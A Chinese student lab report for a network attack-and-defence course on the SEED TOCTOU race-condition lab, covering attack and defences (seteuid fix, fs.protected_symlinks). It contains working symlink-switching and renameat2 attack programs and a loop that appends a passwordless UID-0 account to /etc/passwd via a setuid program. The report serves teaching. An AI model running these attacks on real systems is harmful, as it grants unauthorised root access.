@@ -1,0 +1,494 @@
+课程实践报告
+
+课
+
+程网络攻防技术(314006040)
+
+课序号 2
+作业名称 实验-竞态条件漏洞实验
+评
+
+分
+
+姓
+
+名陈思妍学号 2023141420127
+
+评阅意见
+
+网络攻防技术(314006040)
+
+1 作业题目
+本实验以 SEED 竞态条件漏洞实验为内容，要求利用一个 setuid root 程序
+中的 TOCTOU（检查与使用）竞态条件漏洞获取 root 权限，并对两种防护机
+制进行评估。具体任务如下：
+（1）任务 1 选择目标：以超级用户身份向 /etc/passwd 末尾手动添加记
+录 test:U6aMy0wojraho:0:0:test:/root:/bin/bash，验证是否无需输入口令即可登
+录 test 帐户、登录后是否具有 root 权限；验证完成后删除该记录。
+（2）任务 2.A 模拟慢速机器：在漏洞程序的 access() 与 fopen() 之间插
+入 sleep(10) ， 在 10 秒 时 间 窗 口 内 通 过 符 号 链 接 使 /tmp/XYZ 指 向
+/etc/passwd，演示如何让程序替我们写入具有 root 权限的帐户记录。
+（3）任务 2.B 真正的攻击：编写攻击程序（先 unlink() 再 symlink()）和
+自动监控脚本，反复运行漏洞程序直至攻击成功；分析 /tmp/XYZ 所有者变为
+root 导致攻击失败的现象，并使用 renameat2(RENAME_EXCHANGE) 的原子交
+换策略改进攻击程序。
+（4）防护措施一 最小权限原则：使用 seteuid() 暂时禁用 root 权限修复
+漏洞程序，再次发动攻击，记录观察结果并给出解释。
+（5）防护措施二 Ubuntu 内置方案：开启 fs.protected_symlinks=1 后再
+次攻击，描述观察结果，并回答：此保护方案是如何工作的？它有何限制？
+（6）提交要求：提交带截图的详细实验报告，说明所做的工作与观察到的
+现象，对有趣或令人惊讶的观察结果进行解释；列出重要的代码段并附上解释。
+
+2 实验过程
+（一）漏洞原理：access() 与 fopen() 之间的时间窗口
+存在漏洞的程序 vulp.c 是一个 root 所有的 setuid 程序：普通用户 seed
+运行它时，真实用户 ID 仍为 seed，有效用户 ID 则变为 0，程序因此能够写
+入任何文件。为了避免误覆盖他人文件，程序先用 access() 检查真实用户对
+/tmp/XYZ 的写权限，再以 root 身份用 fopen() 打开同一路径追加用户输入，
+
+网络攻防技术(314006040)
+
+关键代码如下：
+scanf("%50s", buffer);
+if (!access(fn, W_OK)) {
+fp = fopen(fn, "a+");
+
+/* ① 以真实用户 ID 检查 */
+/* ② 以 root 有效用户 ID 打开 */
+
+...
+
+access() 用真实用户 ID 做判断，fopen() 用有效用户 ID 做实际操作，两
+个调用都以字符串 /tmp/XYZ 解析路径，但解析发生在不同时刻。如果攻击者
+能在两次调用之间把 /tmp/XYZ 换成指向 /etc/passwd 的符号链接，access() 检
+查 的 其 实 是 /dev/null （ seed 可 写 ， 检 查 通 过 ） ， fopen() 打 开 的 却 是
+/etc/passwd，而且是以 root 身份打开，于是用户的输入被追加进密码文件。
+这就是典型的 TOCTOU（Time-of-Check to Time-of-Use）竞态条件。它的危险
+不只来自时间窗口，更来自窗口内那把本不需要的 root 特权。
+（二）任务 1：目标选择与魔法口令
+/etc/passwd 每行由七个冒号分隔的字段组成，第三个字段是用户 ID。root
+之所以是 root，是因为它的 UID 为 0，与用户名无关；因此只要向该文件加入
+一条 UID 为 0 的记录，就创建了一个 root 权限帐户。密码字段通常写 x，表
+示哈希存放在 /etc/shadow 中；如果把哈希直接写进第二个字段，系统就不再
+查 询 shadow ， 可 以 省 去 同 时 修 改 shadow 的 麻 烦 。 U6aMy0wojraho 是
+Ubuntu Live CD 中预留的空口令魔法值（第 6 位是数字 0 而非字母 O），把
+它放入密码字段后，su test 无需输入口令即可登录。手动添加该记录并验证，
+既确认了攻击目标可行，也证明后续攻击只要写入同样一行就能取得 root 权限
+（三）任务 2.A：利用放大后的时间窗口
+为了看清窗口，先在 access() 与 fopen() 之间插入 sleep(10)。运行 vulp
+之前让 /tmp/XYZ 指向 /dev/null，access() 以 seed 身份检查会通过；趁程序
+睡眠的 10 秒用 ln -sf /etc/passwd /tmp/XYZ 把链接改指密码文件；sleep 结束
+后 fopen() 以 root 身份打开 /etc/passwd 并追加输入，攻击成功。值得注意
+的是，我们自始至终都没有修改文件名 /tmp/XYZ，改变的只是这个名称在当前
+时刻所指的对象——符号链接正是让“同名不同物”成立的关键。10 秒窗口把这
+一过程放大到肉眼可见，但它只是模拟，真实程序中的窗口只有微秒级。
+
+网络攻防技术(314006040)
+
+（四）任务 2.B：真实竞态攻击
+删除 sleep() 后，单次命中概率极低，必须让攻击程序与目标程序并行运行
+并反复尝试。攻击程序不断 unlink() 旧链接、symlink() 新链接；但链接不能始
+终指向 /etc/passwd：access() 以真实用户 seed 检查，指向 /etc/passwd 时必
+然失败并打印 No permission。因此必须让链接在两个目标之间来回切换——指
+向 /dev/null 时让 access() 通过，指向 /etc/passwd 时让 fopen() 得手，把命
+中交给概率。基础版攻击程序如下：
+#include <unistd.h>
+
+int main()
+{
+while (1) {
+unlink("/tmp/XYZ"); symlink("/dev/null",
+
+"/tmp/XYZ");
+
+usleep(100);
+unlink("/tmp/XYZ"); symlink("/etc/passwd", "/tmp/XYZ");
+usleep(100);
+}
+return 0;
+}
+
+监控脚本循环运行 vulp，每次比较 ls -l /etc/passwd 的输出；一旦密码文
+件被修改就停止循环并输出 STOP 信息。脚本内容如下：
+#!/bin/bash
+CHECK_FILE="ls -l /etc/passwd"
+old=$($CHECK_FILE)
+new=$($CHECK_FILE)
+while [ "$old" == "$new" ]
+do
+echo "test:U6aMy0wojraho:0:0:test:/root:/bin/bash" | ./vulp
+new=$($CHECK_FILE)
+done
+echo "STOP... The passwd file has been changed"
+
+运行期间终端不断出现 No permission 属正常现象，表示该轮 access() 恰
+好看到的是 /etc/passwd；出现 STOP... The passwd file has been changed，说
+明某一次 access() 与 fopen() 之间恰好完成了链接切换，攻击命中。这种攻击
+没有“必然成功”的路径，只有不断提高尝试次数、等待概率兑现。
+
+网络攻防技术(314006040)
+
+（五）攻击程序自身的竞态与原子交换改进
+第一次攻击成功后可以注意到一个隐患：unlink() 与 symlink() 是两个独立
+的 系 统 调 用 ， 它 们 之 间 也 存 在 时 间 窗 口 。 若 vulp 恰 好 在 此 窗 口 内 执 行
+fopen(fn, "a+")，此时文件已被删除，它会以 root 身份新建一个 root 所有的
+/tmp/XYZ；而 /tmp 带黏滞位，seed 无权删除他人拥有的文件，攻击程序从此
+再也无法操作该路径，攻击永久失败。也就是说，攻击者被目标程序的竞态条
+件“反杀”了：我们在攻击一个有竞态漏洞的程序，自己的攻击程序却存在同样
+的竞态。
+解决办法是让替换链接的操作变成原子的。 Linux 的 renameat2() 提供
+RENAME_EXCHANGE 标志，可以在一次系统调用中交换两个路径，不存在中间
+状 态 。 改 进 后 的 攻 击 程 序 只 在 开 始 时 建 立 /tmp/XYZ （ → /dev/null ） 与
+/tmp/ABC（→/etc/passwd）两条链接，循环中只做一次原子交换，代码如下：
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <unistd.h>
+
+int main()
+{
+unsigned int flags = RENAME_EXCHANGE;
+
+/* 两条符号链接只在开始时建立一次 */
+unlink("/tmp/XYZ"); symlink("/dev/null",
+
+"/tmp/XYZ");
+
+unlink("/tmp/ABC"); symlink("/etc/passwd", "/tmp/ABC");
+
+/* 循环内只做原子交换 */
+while (1) {
+renameat2(0, "/tmp/XYZ", 0, "/tmp/ABC", flags);
+usleep(100);
+}
+return 0;
+}
+
+交换之后两条链接的指向互换，下一次交换又会换回来，因此无需反复删
+除和重建。/tmp/XYZ 的指向只会整体地在 /dev/null 与 /etc/passwd 之间切换
+目标程序没有任何机会在“链接不存在”的瞬间创建 root 所有的文件，攻击程序
+
+网络攻防技术(314006040)
+
+自身的竞态条件被彻底消除。
+（六）防护一：最小权限原则
+漏洞的根源不是 access() 检查得不够严，而是程序在不需要 root 的时候
+仍然带着 root 特权。正确的修复是应用最小权限原则：进入 main() 后立即用
+seteuid(getuid()) 把有效用户 ID 降为真实用户 ID，让 access() 与 fopen() 在
+同一个普通用户身份下工作；同时检查 fopen() 的返回值，避免失败后对空指
+针写入。修复后的关键代码如下：
+uid_t euid;
+
+euid = geteuid();
+
+/* 保存有效 uid(root) */
+
+seteuid(getuid());
+
+/* 暂时放弃 root 权限 */
+
+scanf("%50s", buffer);
+
+if (!access(fn, W_OK)) {
+fp = fopen(fn, "a+");
+if (fp == NULL) {
+
+/* 打不开 = 真实用户确实无权写该文件 */
+
+perror("fopen");
+return 1;
+}
+fwrite("\n", sizeof(char), 1, fp);
+fwrite(buffer, sizeof(char), strlen(buffer), fp);
+fclose(fp);
+}
+else printf("No permission \n");
+
+修复后，即使攻击者仍然能在检查与使用之间切换链接，fopen() 也只是一
+个普通用户去打开 /etc/passwd，内核会直接拒绝并返回 NULL，程序打印错误
+而不写入任何内容。窗口依然存在，但窗口内已没有可利用的特权，攻击失败；
+而对用户本来就有权写的文件，程序仍能正常工作，功能不受影响。这正说明
+防护竞态条件的正确思路：与其试图把窗口关死，不如让窗口内没有可被滥用
+的权力。
+（七）防护二：Ubuntu 内置的符号链接保护
+开启 fs.protected_symlinks=1 后，内核对“全局可写 + 黏滞位”目录（如
+
+网络攻防技术(314006040)
+
+/tmp）中的符号链接增加了跟随限制：只有当链接的所有者与跟随进程的文件
+系统 uid 相同，或链接所有者与目录所有者相同时，才允许跟随。本实验中链
+接由 seed 创建（所有者 seed），跟随者是有效 uid 为 0 的 vulp，而 /tmp
+的 所 有 者 是 root ； 两 个 条 件 都 不 满 足 ， 内 核 在 fopen() 跟 随 链 接 时 返 回
+EACCES。至于 access()，内核把它视为“以真实 uid 提出的询问”，此时跟随者
+（seed）与链接所有者（seed）一致，允许跟随，但随后对 /etc/passwd 的写
+权限检查仍以真实用户身份进行，结果是不通过，打印 No permission。两种失
+败叠加，攻击无法成功。
+这一保护的限制也很明显。第一，它只保护黏滞位且全局可写的目录中的
+符号链接，普通目录、非黏滞目录中的链接以及硬链接都不在保护范围内。第
+二，如果攻击者自己拥有目录，链接所有者与目录所有者相同，跟随会被允许，
+保护完全失效，因此它不能替代最小权限原则。第三，它只阻断“借特权跟随他
+人创建的链接”这一种场景，并没有消除 access() 与 fopen() 之间的 TOCTOU
+窗口本身，其他形式的竞态条件仍可能存在。它是一项纵深防御措施，而不是
+根治方案。
+3
+
+实验环境与网络拓扑
+硬件与虚拟化平台：实验在 Windows 主机上的 VMware Workstation 虚拟
+
+机中完成，客户机为 SEED Ubuntu 20.04（x86_64），分配 2 个虚拟 CPU 和
+8 GB 内存，网络采用 NAT 模式。
+软件环境：Ubuntu 20.04 LTS 自带 gcc（9.x）、bash 与 nano；实验以普
+通用户 seed（口令 dees）登录，需要 root 权限的命令通过 sudo 执行；实验
+源码与可执行程序统一放在 ~/racecond 目录中。
+防 护 机 制 初 始 状 态 ： 实 验 开 始 前 执 行
+
+sudo sysctl -w
+
+fs.protected_symlinks=0 与 sudo sysctl -w fs.protected_regular=0，关闭 Ubuntu
+内置的符号链接保护和
+
+/tmp
+
+普通文件保护；任务
+
+6.2
+
+再开启
+
+fs.protected_symlinks=1 进行对照，实验结束后恢复默认值。
+网络拓扑：本实验是单机本地提权实验，攻击者（seed 进程）与目标特权
+程 序 （ vulp ） 运 行 在 同 一 台 虚 拟 机 上 ， 二 者 通 过 /tmp 目 录 中 的 文 件 名
+
+网络攻防技术(314006040)
+
+/tmp/XYZ 发生关联，不涉及网络通信，因此没有额外的网络拓扑。
+
+4 实验步骤
+（一）环境准备：关闭防护机制
+进入工作目录后，先关闭两项内核防护并确认其取值。由于 fs.protected_*
+键的读取同样受 root 权限限制，直接以 seed 身份执行 sysctl 会报 permission
+denied，需要加 sudo。确认结果两项均为 0 后，再编译漏洞程序。
+
+图1
+
+图2
+
+关闭 fs.protected_symlinks 与 fs.protected_regular
+
+确认两项防护机制均已关闭（读取 sysctl 需使用 sudo）
+
+（二）编译 setuid 漏洞程序
+按照讲义编写 vulp.c（图 3），编译后用 chown 把所有者改为 root、
+chmod 4755 设置 setuid 位。图 4 中 ls -l 显示权限为 -rwsr-xr-x、所有者为
+root，说明 setuid 位已生效；此后普通用户 seed 运行 vulp 时，其有效用户
+ID 变为 0，而真实用户 ID 仍为 seed，漏洞的前提由此成立。
+
+网络攻防技术(314006040)
+
+图3
+
+存在竞态条件漏洞的 vulp.c
+
+图 4 编译并设置 setuid 位后的 vulp
+
+（三）任务 1：验证魔法口令
+以 root 身份把 test 记录追加到 /etc/passwd 末尾（图 5）。执行 su test，
+在 Password: 处 直 接 按 回 车 即 可 登 录 ； whoami 显 示 root ， id 显 示
+uid=0(root)，证明魔法口令有效且该帐户拥有 root 权限（图 6）。验证完成后
+删除该记录（图 7），为任务 2 以普通用户身份实施攻击做准备。
+
+图5
+
+向 /etc/passwd 末尾追加 test 帐户记录
+
+网络攻防技术(314006040)
+
+图6
+
+免密登录 test，id 显示 uid=0(root)
+
+图 7 删除 test 帐户记录
+
+（四）任务 2.A：模拟慢速机器
+在 access() 与 fopen() 之间插入 sleep(10)（图 8），重新编译并重新设置
+setuid 位（图 9）。先让 /tmp/XYZ 指向 /dev/null（图 10），再以管道方式运
+行 vulp；在程序暂停的 10 秒内用 ln -sf /etc/passwd /tmp/XYZ 切换链接（图
+11）。10 秒后 fopen() 以 root 身份打开 /etc/passwd，把 test 行写入其中。
+图 12 验证 tail 输出 test 行且 su test 后 uid=0；最后删除 test 行并清理链接
+（图 13）。
+
+网络攻防技术(314006040)
+
+图8
+
+在 access 与 fopen 之间加入 sleep(10)
+
+图9
+
+重新编译并恢复 setuid 位
+
+图 10 让 /tmp/XYZ 指向 /dev/null
+
+网络攻防技术(314006040)
+
+图 11 在 10 秒窗口内把链接切换到 /etc/passwd 并运行 vulp
+
+图 12
+
+任务 2.A 攻击成功：密码文件中出现 test 行且可获取 root 权限
+
+图 13
+
+任务 2.A 收尾：删除 test 行与 /tmp/XYZ
+
+（五）任务 2.B：基础版竞态攻击
+删除 sleep(10) 后重新编译，并用 grep 确认源码中已无 sleep（图 14）。
+攻击程序 attack.c（图 15）在 /dev/null 与 /etc/passwd 之间反复切换符号链
+接；监控脚本（图 16）循环运行 vulp 并比较 ls -l /etc/passwd 的输出。先运
+行 ./attack，再运行 ./attack_process.sh：终端先反复出现 No permission，随后
+输出 STOP... The passwd file has been changed（图 17），表示攻击命中；图 18
+验证 test 帐户再次取得 root 权限。
+
+网络攻防技术(314006040)
+
+图 14
+
+图 15
+
+删除 sleep 后重新编译，确认源码已无 sleep
+
+基础版攻击程序 attack.c（在 /dev/null 与 /etc/passwd 之间切换）
+
+图 16
+
+循环运行 vulp 并监控 /etc/passwd 的脚本
+
+网络攻防技术(314006040)
+
+图 17
+
+基础版攻击成功，脚本输出 STOP 信息
+
+图 18
+
+验证攻击创建的 test 帐户拥有 root 权限
+
+（六）任务 2.B 改进：renameat2 原子交换
+清理上一次写入的 test 行以及 /tmp/XYZ、/tmp/ABC（图 19）；改进版
+attack2.c （ 图 20 ） 只 在 开 始 时 建 立 两 条 链 接 ， 循 环 内 用
+renameat2(RENAME_EXCHANGE) 原子交换它们的指向，避免 unlink()+symlink()
+两步之间被 vulp 抢占而生成 root 所有的 /tmp/XYZ。再次运行监控脚本，很
+快输出 STOP（图 21），图 22 验证 test 帐户的 root 权限。
+
+图 19
+
+改进攻击前的清理：删除 test 行与 /tmp/XYZ、/tmp/ABC
+
+网络攻防技术(314006040)
+
+图 20
+
+使用 renameat2(RENAME_EXCHANGE) 的原子交换攻击程序
+
+图 21
+
+图 22
+
+原子交换攻击成功，脚本输出 STOP 信息
+
+验证原子交换攻击创建的 test 帐户可获取 root 权限
+
+（七）防护一：最小权限原则修复后再次攻击
+编写修复版 vulp_fixed.c（图 23）：进入 main() 后保存有效 uid 并调用
+seteuid(getuid()) 放弃 root 权限，同时对 fopen() 的返回值进行检查。编译并
+重新设置 setuid 位（图 24）。再次攻击前确认两项防护仍为 0、删除 test 行
+并清理链接（图 25）；此处直接读取 sysctl 仍提示 permission denied，说明该
+键的读取同样需要 sudo。攻击运行期间终端只出现 No permission 与 fopen:
+Permission denied（图 26），脚本始终不输出 STOP，攻击失败。
+
+网络攻防技术(314006040)
+
+图 23
+
+最小权限原则修复版 vulp_fixed.c
+
+图 24
+
+图 25
+
+编译修复版并设置 setuid 位
+
+确认防护状态并清理现场（直接读取 sysctl 被拒绝）
+
+网络攻防技术(314006040)
+
+图 26
+
+修复版程序遭受攻击：只出现 No permission 与 fopen: Permission denied
+
+（八）防护二：开启 Ubuntu 内置保护后再次攻击
+先恢复存在漏洞的 vulp 版本（图 27），再开启 fs.protected_symlinks=1
+（图 28）。重新运行攻击：终端交替出现 No permission 与 Segmentation
+fault，脚本永不停止（图 29）。原因是 fopen() 以 root 身份跟随 seed 所有
+的链接时被内核拒绝并返回 NULL，而原程序没有检查返回值，fwrite() 对空指
+针操作触发段错误。图 30 删除 test 行并恢复系统默认防护，实验结束。
+
+图 27
+
+恢复存在漏洞的 vulp 版本
+
+网络攻防技术(314006040)
+
+图 28
+
+图 29
+
+重新开启 fs.protected_symlinks 保护
+
+开启保护后攻击失败：No permission 与 Segmentation fault 交替出现
+
+图 30
+
+实验收尾：确认无 test 记录并恢复系统默认防护
+
+心得体会
+这次实验让我第一次亲手把一个“理论上的时间窗口”变成了 root 权限。以
+前对竞态条件的理解停留在“多线程不加锁会出错”，而 vulp.c 只有单进程、没
+有并发线程，漏洞却真实存在——问题出在 access() 与 fopen() 两次系统调用
+之 间 ， 文 件 名 /tmp/XYZ 的 含 义 可 以 被 第 三 方 悄 悄 改 变 。 这 让 我 认 识 到
+TOCTOU 的本质不只是“数据竞争”，更是“检查与使用之间对象身份的替换”。
+攻击实现中最有意思的是链接的切换策略。我原以为让 /tmp/XYZ 一直指
+向 /etc/passwd 就够了，实际运行时终端却不断刷 No permission：access() 用
+真实用户 seed 做检查，链接指向 /etc/passwd 时永远没有写权限。必须在
+/dev/null 与 /etc/passwd 之间来回切换，让检查落在 /dev/null 上、让打开落
+
+网络攻防技术(314006040)
+
+在 /etc/passwd 上。看到 STOP... 出现的那一刻，我对“概率攻击”和“时间窗口”
+有了具体的感受——成功不是必然，而是大量重复之后概率的兑现。
+更让我意外的是攻击程序自己也有竞态条件：unlink() 与 symlink() 不是原
+子的，目标程序可能在两步之间以 root 创建 /tmp/XYZ，而 /tmp 的黏滞位让
+seed
+
+再 也 删 不 掉 它 ， 攻 击 从 此 永 久 失 败 。 改 用
+
+renameat2(RENAME_EXCHANGE) 原子交换两条链接之后问题消失。这个“攻击
+者的竞态被目标程序反杀”的插曲让我印象很深：无论是写安全代码还是写攻击
+代码，非原子操作都是共同的天敌。
+两种防护的对比也很有启发。seteuid 修复并没有“加强检查”，而是让程序
+干脆不带特权运行——检查和使用都以普通用户身份执行，窗口仍然存在，但
+窗 口 内 已 无 特 权 可 用 ， 这 是 最 小 权 限 原 则 的 威 力 。 Ubuntu
+
+的
+
+protected_symlinks 则是在内核层拒绝 root 跟随 /tmp 中由他人创建的符号链
+接，开启后攻击确实失败；但它的保护范围仅限黏滞位且全局可写的目录，如
+果攻击者拥有目录，链接所有者与目录所有者相同，保护就会失效。它降低了
+风险，却不能替代正确的权限设计。
+实验中的一些小问题也让我积累了经验：读取 fs.protected_* 这类 sysctl
+键同样需要 sudo，直接读取会报 permission denied；每次重新编译 vulp 后都
+必须重新 chown root 和 chmod 4755，否则 setuid 位丢失，攻击怎么都不会
+成功；动手前备份 /etc/passwd、给虚拟机拍快照，才能在实验出错时从容恢复
+整体上，这次实验把课堂上的 TOCTOU、最小权限和符号链接保护串成了一条
+完整的攻防链条，收获很大。
+
+
